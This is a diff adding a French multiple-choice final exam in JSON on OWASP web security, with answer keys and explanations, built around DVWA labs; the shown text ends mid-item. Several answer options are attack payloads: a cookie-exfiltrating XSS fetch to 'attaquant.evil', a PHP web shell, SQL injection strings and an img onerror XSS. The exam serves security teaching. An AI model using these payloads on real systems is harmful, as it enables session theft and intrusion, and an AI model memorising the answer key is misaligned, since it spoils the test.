@@ -1,0 +1,850 @@
+{
+  "title": "Examen final — Sécurité Web (OWASP)",
+  "questions": [
+    {
+      "id": "e1",
+      "tags": [
+        "dvwa",
+        "chapitre-1"
+      ],
+      "correct": 0,
+      "options": [
+        "DVWA (Damn Vulnerable Web Application)",
+        "Metasploitable3",
+        "Burp Suite",
+        "OWASP ZAP"
+      ],
+      "question": "Quel outil est utilisé dans les labs Nyx comme cible volontairement vulnérable pour s'entraîner légalement au test web ?",
+      "difficulty": "easy",
+      "explanation": "DVWA est la cible délibérément vulnérable utilisée dans les labs Nyx pour l'apprentissage légal."
+    },
+    {
+      "id": "e2",
+      "tags": [
+        "owasp-top10",
+        "chapitre-1"
+      ],
+      "correct": 0,
+      "options": [
+        "A03 - Injection",
+        "A01 - Broken Access Control",
+        "A02 - Cryptographic Failures",
+        "A07 - Identification and Authentication Failures"
+      ],
+      "question": "Quelle catégorie de l'OWASP Top 10 2021 couvre l'injection SQL, de commande ou de template ?",
+      "difficulty": "easy",
+      "explanation": "A03 - Injection couvre les injections SQL, de commande ou de template selon le référentiel présenté au chapitre 1."
+    },
+    {
+      "id": "e3",
+      "tags": [
+        "fondamentaux",
+        "chapitre-1"
+      ],
+      "correct": 0,
+      "options": [
+        "Parce qu'un pare-feu ne peut pas filtrer le port 443 sans casser le service lui-même",
+        "Parce que les navigateurs ignorent systématiquement les règles de pare-feu",
+        "Parce que DVWA est installé par défaut sur tous les serveurs",
+        "Parce que HTTPS désactive automatiquement tous les pare-feux"
+      ],
+      "question": "Pourquoi une application web publique est-elle 'par construction' exposée à quiconque sur Internet ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 1 explique que le port 443 doit rester ouvert pour que le service fonctionne, rendant la sécurité dépendante du code et de la configuration."
+    },
+    {
+      "id": "e4",
+      "tags": [
+        "gobuster",
+        "chapitre-2"
+      ],
+      "correct": 0,
+      "options": [
+        "Gobuster",
+        "Hydra",
+        "sqlmap",
+        "searchsploit"
+      ],
+      "question": "Quel outil permet de découvrir des répertoires, fichiers et sous-domaines par brute-force de wordlist ?",
+      "difficulty": "easy",
+      "explanation": "Gobuster, présenté au chapitre 2, découvre répertoires, fichiers et sous-domaines par brute-force de wordlist."
+    },
+    {
+      "id": "e5",
+      "tags": [
+        "reconnaissance",
+        "chapitre-2"
+      ],
+      "correct": 0,
+      "options": [
+        "Les en-têtes Server / X-Powered-By",
+        "La couleur de fond de la page d'accueil",
+        "Le nombre de cookies présents",
+        "La taille du favicon"
+      ],
+      "question": "Quel indice HTTP révèle typiquement le serveur web et le langage backend utilisés par une cible ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 2 identifie les en-têtes Server / X-Powered-By comme révélant serveur web et langage backend."
+    },
+    {
+      "id": "e6",
+      "tags": [
+        "burp-suite",
+        "chapitre-2"
+      ],
+      "correct": 0,
+      "options": [
+        "Proxy (avec 'Intercept is on')",
+        "Repeater",
+        "Intruder",
+        "Decoder"
+      ],
+      "question": "Dans Burp Suite, quel onglet permet d'intercepter une requête avant son envoi vers le serveur ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 2 décrit l'onglet Proxy, avec Intercept activé, comme celui affichant chaque requête avant envoi."
+    },
+    {
+      "id": "e7",
+      "tags": [
+        "sqli",
+        "chapitre-3"
+      ],
+      "correct": 0,
+      "options": [
+        "Un contournement d'authentification par injection SQL",
+        "Une attaque XSS réfléchie",
+        "Une attaque SSRF vers une ressource interne",
+        "Une élévation de privilèges verticale"
+      ],
+      "question": "Quelle syntaxe SQL classique `' OR '1'='1` illustre-t-elle ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 3 présente cette charge comme l'exemple pédagogique classique de contournement d'authentification par injection SQL."
+    },
+    {
+      "id": "e8",
+      "tags": [
+        "sqli",
+        "chapitre-3"
+      ],
+      "correct": 0,
+      "options": [
+        "Error-based",
+        "Union-based",
+        "Boolean-blind",
+        "Time-blind"
+      ],
+      "question": "Quel type d'injection SQL exploite les messages d'erreur renvoyés par le serveur pour extraire des données directement ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 3 définit l'injection error-based comme celle exploitant les messages d'erreur SQL pour extraire des données."
+    },
+    {
+      "id": "e9",
+      "tags": [
+        "sqlmap",
+        "chapitre-3"
+      ],
+      "correct": 0,
+      "options": [
+        "Transforme l'injection SQL en exécution de commandes système si les privilèges SQL le permettent",
+        "Liste uniquement les bases de données accessibles",
+        "Chiffre automatiquement la connexion à la base de données",
+        "Génère un rapport PDF du test"
+      ],
+      "question": "Que fait l'option `--os-shell` de sqlmap ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 3 précise que --os-shell transforme une injection SQL en exécution de commandes système si le compte SQL dispose des privilèges suffisants."
+    },
+    {
+      "id": "e10",
+      "tags": [
+        "sqli",
+        "chapitre-3"
+      ],
+      "correct": 0,
+      "options": [
+        "Pour neutraliser le reste de la requête originale et éviter une erreur de syntaxe",
+        "Pour chiffrer la charge injectée",
+        "Pour activer le mode debug du serveur",
+        "Pour forcer une réponse en JSON"
+      ],
+      "question": "Pourquoi le commentaire SQL `-- -` (avec l'espace final) est-il utilisé dans une injection ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 3 explique que ce commentaire neutralise le reste de la requête originale, évitant une erreur de syntaxe."
+    },
+    {
+      "id": "e11",
+      "tags": [
+        "sqli",
+        "defense",
+        "chapitre-3"
+      ],
+      "correct": 0,
+      "options": [
+        "Les requêtes préparées (prepared statements) avec paramètres liés",
+        "Un WAF correctement configuré seul",
+        "La désactivation du protocole HTTPS",
+        "L'obfuscation du code source PHP"
+      ],
+      "question": "Quelle est la seule contre-mesure réellement fiable contre l'injection SQL, selon le cours ?",
+      "difficulty": "hard",
+      "explanation": "Le chapitre 3 identifie les requêtes préparées comme la seule protection réellement fiable contre l'injection SQL."
+    },
+    {
+      "id": "e12",
+      "tags": [
+        "xss",
+        "chapitre-4"
+      ],
+      "correct": 0,
+      "options": [
+        "XSS Réfléchi",
+        "XSS Stocké",
+        "XSS DOM-based",
+        "XSS Second-order"
+      ],
+      "question": "Quel type de XSS nécessite de piéger la victime via un lien, le payload étant renvoyé immédiatement sans stockage ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 4 définit le XSS réfléchi comme celui renvoyé immédiatement dans la réponse, nécessitant de piéger la victime via un lien."
+    },
+    {
+      "id": "e13",
+      "tags": [
+        "xss",
+        "cookie-theft",
+        "chapitre-4"
+      ],
+      "correct": 0,
+      "options": [
+        "<script>fetch('http://attaquant.evil/steal?c=' + document.cookie)</script>",
+        "' OR '1'='1",
+        "<?php system($_GET['cmd']); ?>",
+        "SLEEP(5)"
+      ],
+      "question": "Quel payload permet d'exfiltrer le cookie de session d'une victime vers un serveur contrôlé par l'attaquant ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 4 illustre l'exfiltration de cookie via un fetch JavaScript vers un serveur contrôlé par l'attaquant."
+    },
+    {
+      "id": "e14",
+      "tags": [
+        "csp",
+        "chapitre-4"
+      ],
+      "correct": 0,
+      "options": [
+        "Une Content Security Policy (CSP) restrictive",
+        "Un rate limiting sur le formulaire de connexion",
+        "Un compte SQL aux privilèges restreints",
+        "Une wordlist plus longue pour gobuster"
+      ],
+      "question": "Quelle mesure de défense en profondeur peut empêcher l'exécution d'un script injecté même si le XSS parvient à s'insérer dans la page ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 4 présente la CSP comme mesure de défense en profondeur pouvant empêcher l'exécution d'un script injecté."
+    },
+    {
+      "id": "e15",
+      "tags": [
+        "xss",
+        "methodologie",
+        "chapitre-4"
+      ],
+      "correct": 0,
+      "options": [
+        "Pour confirmer l'exécution du JavaScript sans perturber inutilement l'application pendant la détection",
+        "Parce que le vol de cookie ne fonctionne jamais en pratique",
+        "Parce que alert(1) est le seul payload accepté par les navigateurs modernes",
+        "Parce que cela évite d'avoir à identifier le contexte d'injection"
+      ],
+      "question": "Pourquoi commence-t-on généralement un test XSS par un payload neutre comme `<script>alert(1)</script>` plutôt que directement par un vol de cookie ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 4 recommande un payload neutre pour confirmer l'exécution sans perturber l'application, avant de construire un payload d'impact réel."
+    },
+    {
+      "id": "e16",
+      "tags": [
+        "hydra",
+        "chapitre-5"
+      ],
+      "correct": 0,
+      "options": [
+        "Hydra",
+        "Gobuster",
+        "sqlmap",
+        "whatweb"
+      ],
+      "question": "Quel outil ce cours utilise-t-il pour automatiser un bruteforce contre SSH, FTP ou un formulaire web ?",
+      "difficulty": "easy",
+      "explanation": "Hydra, présenté au chapitre 5, automatise les attaques par dictionnaire contre SSH, FTP et formulaires web."
+    },
+    {
+      "id": "e17",
+      "tags": [
+        "jwt",
+        "chapitre-5"
+      ],
+      "correct": 0,
+      "options": [
+        "Non, il est seulement signé — son payload reste lisible en Base64",
+        "Oui, il est systématiquement chiffré en AES-256",
+        "Oui, mais uniquement si l'algorithme est RS256",
+        "Non, et il n'est pas non plus signé"
+      ],
+      "question": "Un JWT est-il chiffré par défaut ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 5 précise qu'un JWT est signé mais pas chiffré par défaut, son payload restant lisible en Base64."
+    },
+    {
+      "id": "e18",
+      "tags": [
+        "authentification",
+        "enumeration",
+        "chapitre-5"
+      ],
+      "correct": 0,
+      "options": [
+        "Ils permettent à un attaquant d'énumérer les comptes valides sans casser aucun mot de passe",
+        "Ils révèlent systématiquement le mot de passe en clair",
+        "Ils empêchent Hydra de fonctionner correctement",
+        "Ils sont uniquement un problème d'ergonomie, pas de sécurité"
+      ],
+      "question": "Pourquoi des messages d'erreur différenciés ('utilisateur inconnu' vs 'mot de passe incorrect') constituent-ils une faille de sécurité ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 5 explique que ces messages permettent d'énumérer les comptes valides, même sans casser un mot de passe."
+    },
+    {
+      "id": "e19",
+      "tags": [
+        "mfa",
+        "chapitre-5"
+      ],
+      "correct": 0,
+      "options": [
+        "L'authentification multifacteur (MFA)",
+        "La désactivation complète des logs serveur",
+        "Le chiffrement AES du mot de passe côté client uniquement",
+        "L'utilisation exclusive de cookies non-HttpOnly"
+      ],
+      "question": "Quelle mesure est présentée comme la plus efficace contre l'ensemble combiné des failles d'authentification courantes ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 5 présente le MFA comme la mesure la plus efficace contre l'ensemble des failles d'authentification combinées."
+    },
+    {
+      "id": "e20",
+      "tags": [
+        "idor",
+        "chapitre-6"
+      ],
+      "correct": 0,
+      "options": [
+        "Modifier l'identifiant (ex: id=1043) et observer si l'accès à la ressource d'un autre utilisateur est accordé",
+        "Envoyer la requête 1000 fois pour saturer le serveur",
+        "Ajouter un payload XSS dans le paramètre id",
+        "Vérifier si le serveur répond en moins de 5 secondes"
+      ],
+      "question": "Que teste-t-on concrètement pour détecter une IDOR sur une URL comme `GET /facture?id=1042` ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 6 décrit ce test comme la modification directe de l'identifiant pour vérifier si l'accès à la ressource d'un autre utilisateur est accordé."
+    },
+    {
+      "id": "e21",
+      "tags": [
+        "privilege-escalation",
+        "chapitre-6"
+      ],
+      "correct": 0,
+      "options": [
+        "L'horizontale touche un utilisateur de même niveau, la verticale accède à un niveau de privilège supérieur",
+        "L'horizontale ne concerne que les API, la verticale que les interfaces web",
+        "La verticale est toujours moins grave que l'horizontale",
+        "Il n'y a aucune différence, ce sont des synonymes"
+      ],
+      "question": "Quelle est la différence entre élévation de privilèges horizontale et verticale ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 6 définit précisément cette distinction entre élévation horizontale et verticale."
+    },
+    {
+      "id": "e22",
+      "tags": [
+        "methodologie",
+        "chapitre-6"
+      ],
+      "correct": 0,
+      "options": [
+        "Une matrice croisée rôles × endpoints, testée avec un compte par niveau de privilège",
+        "Un unique compte administrateur suffit pour tout tester",
+        "Uniquement l'inspection visuelle de l'interface utilisateur",
+        "Un scan gobuster suffit à couvrir le contrôle d'accès"
+      ],
+      "question": "Quelle méthodologie ce chapitre recommande-t-il pour tester systématiquement le contrôle d'accès sur une application ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 6 recommande une matrice croisée rôles × endpoints comme méthodologie de test du contrôle d'accès."
+    },
+    {
+      "id": "e23",
+      "tags": [
+        "ssrf",
+        "chapitre-7"
+      ],
+      "correct": 0,
+      "options": [
+        "SSRF (Server-Side Request Forgery)",
+        "XSS DOM-based",
+        "Injection SQL union-based",
+        "Bruteforce Hydra"
+      ],
+      "question": "Quel type d'attaque force le serveur à effectuer une requête vers une ressource interne normalement inaccessible depuis Internet ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 7 définit le SSRF comme forçant le serveur à effectuer une requête vers une ressource interne normalement inaccessible."
+    },
+    {
+      "id": "e24",
+      "tags": [
+        "cve",
+        "chapitre-7"
+      ],
+      "correct": 0,
+      "options": [
+        "La base NVD ou searchsploit",
+        "Les logs Redis du serveur applicatif",
+        "Le fichier robots.txt uniquement",
+        "L'historique de navigation du testeur"
+      ],
+      "question": "Que consulte-t-on typiquement pour trouver des vulnérabilités publiées correspondant à une version exacte d'un CMS ou framework ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 7 recommande de consulter la base NVD ou searchsploit pour rechercher des CVE associées à une version précise."
+    },
+    {
+      "id": "e25",
+      "tags": [
+        "misconfiguration",
+        "headers",
+        "chapitre-7"
+      ],
+      "correct": 0,
+      "options": [
+        "Elle facilite des attaques comme le clickjacking ou le MITM",
+        "Elle empêche systématiquement le chargement de la page",
+        "Elle est sans impact réel sur la sécurité de l'application",
+        "Elle ne concerne que les applications utilisant JWT"
+      ],
+      "question": "Pourquoi l'absence d'en-têtes de sécurité comme X-Frame-Options ou CSP est-elle considérée comme une erreur de configuration à risque ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 7 précise que l'absence de ces en-têtes facilite le clickjacking et les attaques MITM."
+    },
+    {
+      "id": "e26",
+      "tags": [
+        "cvss",
+        "chapitre-8"
+      ],
+      "correct": 0,
+      "options": [
+        "Le CVSS (Common Vulnerability Scoring System)",
+        "Le CVE (Common Vulnerabilities and Exposures)",
+        "Le CWE (Common Weakness Enumeration)",
+        "Le WAF (Web Application Firewall)"
+      ],
+      "question": "Quel système attribue un score de 0 à 10 à chaque vulnérabilité selon des critères objectifs comme le vecteur d'attaque et l'impact ?",
+      "difficulty": "easy",
+      "explanation": "Le chapitre 8 présente le CVSS comme le système attribuant un score de 0 à 10 selon des critères objectifs."
+    },
+    {
+      "id": "e27",
+      "tags": [
+        "rapport",
+        "chapitre-8"
+      ],
+      "correct": 0,
+      "options": [
+        "La synthèse exécutive",
+        "Les annexes techniques",
+        "Le détail de chaque vulnérabilité",
+        "La méthodologie détaillée"
+      ],
+      "question": "Quelle section d'un rapport de pentest est destinée à la direction, sans jargon technique ?",
+      "difficulty": "medium",
+      "explanation": "Le chapitre 8 décrit la synthèse exécutive comme destinée à la direction, sans jargon technique."
+    },
+    {
+      "id": "e28",
+      "tags": [
+        "rapport",
+        "methodologie",
+        "chapitre-8"
+      ],
+      "correct": 0,
+      "options": [
+        "Parce que le client doit pouvoir reproduire le problème pour valider le correctif appliqué",
+        "Parce que cela viole automatiquement les règles du CVSS",
+        "Parce qu'un rapport doit toujours dépasser 100 pages pour être valide",
+        "Parce que cela empêche l'utilisation de sqlmap lors du test"
+      ],
+      "question": "Pourquoi un rapport sans preuve de concept reproductible est-il jugé peu crédible et problématique dans ce chapitre ?",
+      "difficulty": "hard",
+      "explanation": "Le chapitre 8 précise que le client doit pouvoir reproduire le problème pour valider la correction, d'où l'importance d'une preuve de concept reproductible."
+    },
+    {
+      "id": "e29",
+      "question": "Selon l'OWASP Top 10 2021, quelle catégorie couvre l'absence ou la faiblesse du chiffrement des données ?",
+      "options": [
+        "A01 - Broken Access Control",
+        "A02 - Cryptographic Failures",
+        "A03 - Injection",
+        "A05 - Security Misconfiguration"
+      ],
+      "correct": 1,
+      "explanation": "A02 - Cryptographic Failures couvre le chiffrement absent, faible ou mal implémenté, distinct de A01 (contrôle d'accès), A03 (injection) et A05 (configuration).",
+      "difficulty": "easy",
+      "tags": [
+        "owasp",
+        "cryptographie",
+        "fondamentaux"
+      ]
+    },
+    {
+      "id": "e30",
+      "question": "Quel est le rôle d'un navigateur configuré pour pointer son proxy HTTP/HTTPS vers 127.0.0.1:8080 ?",
+      "options": [
+        "Chiffrer automatiquement tout le trafic HTTPS",
+        "Permettre à l'outil d'interception (Burp Suite/ZAP) d'observer et de modifier chaque requête avant son envoi",
+        "Bloquer automatiquement les scripts malveillants",
+        "Accélérer la découverte de contenu par brute-force"
+      ],
+      "correct": 1,
+      "explanation": "Faire pointer le navigateur vers le proxy local de Burp Suite ou OWASP ZAP place l'outil entre le navigateur et la cible, ce qui permet d'intercepter et de modifier chaque requête avant envoi.",
+      "difficulty": "easy",
+      "tags": [
+        "burp",
+        "environnement",
+        "proxy"
+      ]
+    },
+    {
+      "id": "e31",
+      "question": "Que permet de découvrir la commande `gobuster fuzz -u \"http://10.10.0.10/page.php?FUZZ=test\" -w params.txt` ?",
+      "options": [
+        "Des sous-domaines associés au domaine cible",
+        "Des répertoires et fichiers accessibles via brute-force",
+        "Des paramètres cachés acceptés par une page",
+        "Des comptes utilisateurs valides sur l'application"
+      ],
+      "correct": 2,
+      "explanation": "Le mode `fuzz` de gobuster teste une liste de valeurs à l'emplacement du marqueur FUZZ dans l'URL, ce qui permet ici de découvrir des paramètres de requête cachés acceptés par la page.",
+      "difficulty": "medium",
+      "tags": [
+        "gobuster",
+        "reconnaissance",
+        "fuzzing"
+      ]
+    },
+    {
+      "id": "e32",
+      "question": "Pourquoi est-il recommandé d'inclure des extensions comme `.bak`, `.old` ou `~` lors d'une découverte de contenu par brute-force ?",
+      "options": [
+        "Elles indiquent systématiquement qu'un pare-feu applicatif est actif",
+        "Ces fichiers de sauvegarde oubliés peuvent contenir le code source complet, y compris des identifiants codés en dur",
+        "Elles permettent de contourner directement l'authentification multifacteur",
+        "Elles révèlent uniquement la version du système d'exploitation du serveur"
+      ],
+      "correct": 1,
+      "explanation": "Les fichiers de sauvegarde oubliés (.bak, .old, ~) contiennent parfois le code source complet d'une page, y compris des identifiants de connexion à une base de données codés en dur.",
+      "difficulty": "easy",
+      "tags": [
+        "reconnaissance",
+        "gobuster",
+        "fuite-information"
+      ]
+    },
+    {
+      "id": "e33",
+      "question": "Que permettent les 'stacked queries' dans une injection SQL, lorsque le driver de connexion les autorise ?",
+      "options": [
+        "Exécuter uniquement des requêtes SELECT supplémentaires en lecture seule",
+        "Exécuter des requêtes de modification (INSERT/UPDATE/DROP) séparées par un point-virgule, en plus de la requête initiale",
+        "Chiffrer automatiquement les données extraites de la base",
+        "Contourner un WAF sans jamais modifier la charge envoyée"
+      ],
+      "correct": 1,
+      "explanation": "Les stacked queries exécutent plusieurs requêtes séparées par un point-virgule dans une seule injection, permettant un INSERT/UPDATE/DROP et non plus seulement un SELECT, si le moteur et le driver l'autorisent.",
+      "difficulty": "hard",
+      "tags": [
+        "sql-injection",
+        "stacked-queries",
+        "sqlmap"
+      ]
+    },
+    {
+      "id": "e34",
+      "question": "Dans sqlmap, à quoi servent les scripts 'tamper' comme `space2comment` ou `randomcase` ?",
+      "options": [
+        "Automatiser l'extraction complète d'une base de données",
+        "Réécrire la charge d'injection pour contourner un filtrage naïf (WAF) sans changer son effet",
+        "Chiffrer la connexion entre sqlmap et la cible",
+        "Générer automatiquement un score CVSS pour la vulnérabilité détectée"
+      ],
+      "correct": 1,
+      "explanation": "Les tamper scripts de sqlmap transforment la charge (espaces, casse, etc.) pour contourner un WAF bloquant les motifs d'injection évidents, sans changer l'effet de l'injection.",
+      "difficulty": "hard",
+      "tags": [
+        "sqlmap",
+        "waf",
+        "sql-injection"
+      ]
+    },
+    {
+      "id": "e35",
+      "question": "Concernant l'injection SQL de type 'second-order' (différée), lesquelles de ces affirmations sont vraies ? (2 réponses)",
+      "options": [
+        "La charge est stockée sans effet immédiat, puis interprétée plus tard par une requête différente",
+        "Elle nécessite obligatoirement un compte disposant de droits d'administration complets sur la base",
+        "Elle peut se déclencher quand un champ comme 'nom', stocké, est réutilisé tel quel dans un rapport admin",
+        "Elle est automatiquement détectée par le mode `--batch` de sqlmap sans configuration supplémentaire"
+      ],
+      "correct": [
+        0,
+        2
+      ],
+      "explanation": "Une injection second-order stocke la charge sans effet immédiat ; elle n'est interprétée que plus tard, par exemple quand un champ 'nom' réutilisé tel quel est traité par une requête différente (ex: un rapport admin).",
+      "difficulty": "hard",
+      "tags": [
+        "sql-injection",
+        "second-order",
+        "sqlmap"
+      ]
+    },
+    {
+      "id": "e36",
+      "question": "Qu'est-ce qui caractérise le XSS DOM-based par rapport aux XSS stocké et réfléchi ?",
+      "options": [
+        "Le payload est enregistré côté serveur dans une base de données",
+        "Le payload n'atteint jamais le serveur : il est exécuté entièrement côté client via une manipulation JavaScript du DOM",
+        "Il nécessite obligatoirement un lien envoyé par e-mail à la victime",
+        "Il ne fonctionne que si le cookie de session n'a pas l'attribut HttpOnly"
+      ],
+      "correct": 1,
+      "explanation": "Contrairement au XSS stocké ou réfléchi, le XSS DOM-based n'atteint jamais le serveur : le payload est exécuté entièrement côté client via une manipulation JavaScript du DOM.",
+      "difficulty": "medium",
+      "tags": [
+        "xss",
+        "dom-based"
+      ]
+    },
+    {
+      "id": "e37",
+      "question": "Si la balise `<script>` est filtrée par l'application, quel payload permet malgré tout d'exécuter du JavaScript ?",
+      "options": [
+        "`<img src=x onerror=\"alert(document.cookie)\">`",
+        "`SELECT * FROM users WHERE 1=1`",
+        "`'; DROP TABLE users;--`",
+        "`<a href=\"http://site.com\">lien</a>`"
+      ],
+      "correct": 0,
+      "explanation": "Quand la balise <script> est filtrée, un gestionnaire d'événement comme onerror sur une balise <img> permet d'exécuter du JavaScript arbitraire dans le navigateur de la victime.",
+      "difficulty": "medium",
+      "tags": [
+        "xss",
+        "payload",
+        "contournement-filtre"
+      ]
+    },
+    {
+      "id": "e38",
+      "question": "À quoi sert précisément l'attribut `HttpOnly` sur un cookie de session ?",
+      "options": [
+        "Il chiffre le contenu du cookie sur le réseau",
+        "Il empêche la transmission du cookie en dehors du protocole HTTPS",
+        "Il rend le cookie inaccessible à JavaScript (document.cookie), limitant l'impact d'un XSS",
+        "Il bloque automatiquement toute requête provenant d'une autre origine"
+      ],
+      "correct": 2,
+      "explanation": "L'attribut HttpOnly rend le cookie inaccessible à document.cookie, ce qui empêche son exfiltration via JavaScript même si un XSS parvient à s'exécuter sur la page.",
+      "difficulty": "medium",
+      "tags": [
+        "xss",
+        "cookies",
+        "httponly"
+      ]
+    },
+    {
+      "id": "e39",
+      "question": "En quoi consiste l'attaque JWT par 'algorithme none' ?",
+      "options": [
+        "Modifier le header du token pour indiquer alg:none et supprimer la signature, acceptée par certaines implémentations",
+        "Deviner la clé secrète HMAC par bruteforce avec Hydra",
+        "Réutiliser la clé publique RSA connue comme secret HMAC pour forger une signature",
+        "Chiffrer le payload du token avec un algorithme plus faible"
+      ],
+      "correct": 0,
+      "explanation": "L'attaque 'algorithme none' consiste à modifier le header du JWT pour indiquer alg:none et supprimer la signature ; certaines implémentations serveur l'acceptent à tort comme un token valide.",
+      "difficulty": "hard",
+      "tags": [
+        "jwt",
+        "authentification"
+      ]
+    },
+    {
+      "id": "e40",
+      "question": "Dans la syntaxe Hydra `http-post-form \"/login.php:username=^USER^&password=^PASS^:Invalid credentials\"`, à quoi correspond la troisième partie (après le second deux-points) ?",
+      "options": [
+        "Le chemin du formulaire de connexion à cibler",
+        "La wordlist des mots de passe à tester",
+        "La condition qui indique un échec de connexion",
+        "Le nombre de threads utilisés par Hydra"
+      ],
+      "correct": 2,
+      "explanation": "La syntaxe http-post-form de Hydra suit le format chemin:paramètres_avec_marqueurs:condition_d_échec — la troisième partie identifie le message renvoyé en cas d'échec, pour distinguer les tentatives réussies.",
+      "difficulty": "medium",
+      "tags": [
+        "hydra",
+        "bruteforce",
+        "authentification"
+      ]
+    },
+    {
+      "id": "e41",
+      "question": "Parmi les affirmations suivantes sur l'authentification et les sessions, lesquelles sont vraies selon ce cours ? (2 réponses)",
+      "options": [
+        "Un identifiant de session prévisible ou faiblement aléatoire peut être deviné par un attaquant",
+        "L'utilisation exclusive de HTTPS rend toute attaque par bruteforce impossible",
+        "Transmettre les identifiants via une requête GET les expose dans les logs serveur et l'historique du navigateur",
+        "Un JWT signé est automatiquement chiffré, son contenu n'est donc jamais lisible"
+      ],
+      "correct": [
+        0,
+        2
+      ],
+      "explanation": "Un session ID prévisible peut être deviné, et transmettre des identifiants en GET les expose dans logs, historique et en-têtes Referer. HTTPS ne protège pas contre le bruteforce, et un JWT signé n'est pas chiffré par défaut.",
+      "difficulty": "medium",
+      "tags": [
+        "authentification",
+        "sessions",
+        "jwt"
+      ]
+    },
+    {
+      "id": "e42",
+      "question": "Depuis l'édition 2021 de l'OWASP Top 10, quelle catégorie occupe la première place, devant l'injection ?",
+      "options": [
+        "A02 - Cryptographic Failures",
+        "A01 - Broken Access Control (contrôle d'accès cassé)",
+        "A05 - Security Misconfiguration",
+        "SSRF (Server-Side Request Forgery)"
+      ],
+      "correct": 1,
+      "explanation": "Depuis 2021, le contrôle d'accès cassé (Broken Access Control, A01) occupe la première place de l'OWASP Top 10, devant l'injection.",
+      "difficulty": "easy",
+      "tags": [
+        "owasp",
+        "controle-acces"
+      ]
+    },
+    {
+      "id": "e43",
+      "question": "Pourquoi masquer un bouton ou un lien administrateur uniquement côté frontend n'est-il pas considéré comme un contrôle d'accès valide ?",
+      "options": [
+        "Parce que cela ralentit le chargement de la page pour tous les utilisateurs",
+        "Parce qu'un utilisateur peut toujours accéder directement à l'endpoint correspondant si le contrôle n'est pas vérifié côté serveur",
+        "Parce que cela déclenche automatiquement une alerte dans la Content Security Policy",
+        "Parce que cela nécessite un certificat SSL valide pour fonctionner"
+      ],
+      "correct": 1,
+      "explanation": "Masquer un lien côté frontend n'est que de la sécurité par l'obscurité : le contrôle doit être appliqué côté serveur à chaque requête, sinon un utilisateur peut accéder directement à l'endpoint en le devinant ou en l'appelant directement.",
+      "difficulty": "medium",
+      "tags": [
+        "controle-acces",
+        "idor"
+      ]
+    },
+    {
+      "id": "e44",
+      "question": "Quel principe général ce cours met-il en avant concernant les identifiants, rôles ou permissions envoyés par le client ?",
+      "options": [
+        "Ils peuvent être acceptés tels quels si la connexion est chiffrée en HTTPS",
+        "Ils doivent toujours être revalidés côté serveur avant d'accorder un accès",
+        "Ils sont fiables dès lors qu'ils proviennent d'un cookie signé par JWT",
+        "Ils ne posent un risque que pour les comptes administrateurs"
+      ],
+      "correct": 1,
+      "explanation": "Le principe central est de ne jamais faire confiance à un identifiant, un rôle ou une permission envoyé par le client sans le revalider côté serveur, quel que soit le canal de transmission.",
+      "difficulty": "medium",
+      "tags": [
+        "controle-acces",
+        "methodologie"
+      ]
+    },
+    {
+      "id": "e45",
+      "question": "Pourquoi l'adresse `169.254.169.254` est-elle une cible privilégiée dans une attaque SSRF sur une infrastructure cloud comme AWS ?",
+      "options": [
+        "Elle correspond au serveur DNS public utilisé par défaut",
+        "Elle expose les métadonnées de l'instance, potentiellement des identifiants IAM temporaires",
+        "Elle héberge systématiquement le panneau d'administration du CMS",
+        "Elle redirige automatiquement vers le tableau de bord Docker de l'hôte"
+      ],
+      "correct": 1,
+      "explanation": "Sur une infrastructure cloud comme AWS, l'adresse 169.254.169.254 expose les métadonnées de l'instance, dont potentiellement des identifiants IAM temporaires — un vecteur central de plusieurs incidents SSRF majeurs.",
+      "difficulty": "medium",
+      "tags": [
+        "ssrf",
+        "cloud",
+        "metadata"
+      ]
+    },
+    {
+      "id": "e46",
+      "question": "Quel est le risque principal si le mode debug (ex: `DEBUG=True` en Django/Flask) reste actif en production ?",
+      "options": [
+        "Cela ralentit uniquement les performances du serveur",
+        "Cela peut exposer une console de débogage interactive permettant l'exécution de code arbitraire",
+        "Cela force automatiquement l'utilisation de HTTP au lieu de HTTPS",
+        "Cela désactive uniquement l'affichage des logs d'erreurs"
+      ],
+      "correct": 1,
+      "explanation": "Un mode debug actif en production peut exposer une console de débogage interactive intégrée permettant l'exécution de code arbitraire, une des découvertes les plus critiques possibles lors d'un audit de configuration.",
+      "difficulty": "medium",
+      "tags": [
+        "misconfiguration",
+        "debug"
+      ]
+    },
+    {
+      "id": "e47",
+      "question": "Un score CVSS de 9.8, comme celui attribué à une injection SQL donnant un accès administrateur complet à la base de données, correspond à quelle sévérité ?",
+      "options": [
+        "Faible",
+        "Moyenne",
+        "Élevée",
+        "Critique"
+      ],
+      "correct": 3,
+      "explanation": "Un score CVSS entre 9.0 et 10.0, comme 9.8, correspond à une sévérité critique — la catégorie la plus haute du barème présenté dans ce chapitre.",
+      "difficulty": "easy",
+      "tags": [
+        "cvss",
+        "rapport"
+      ]
+    },
+    {
+      "id": "e48",
+      "question": "Parmi les erreurs fréquentes commises par les débutants dans la rédaction d'un rapport de pentest, lesquelles sont citées dans ce chapitre ? (2 réponses)",
+      "options": [
+        "Copier-coller la sortie brute d'un outil sans l'expliquer en langage clair",
+        "Toujours inclure un score CVSS même quand il n'est pas pertinent pour la vulnérabilité",
+        "Oublier de documenter ce qui a été testé sans trouver de vulnérabilité",
+        "Utiliser trop peu de captures d'écran dans la synthèse exécutive destinée à la direction"
+      ],
+      "correct": [
+        0,
+        2
+      ],
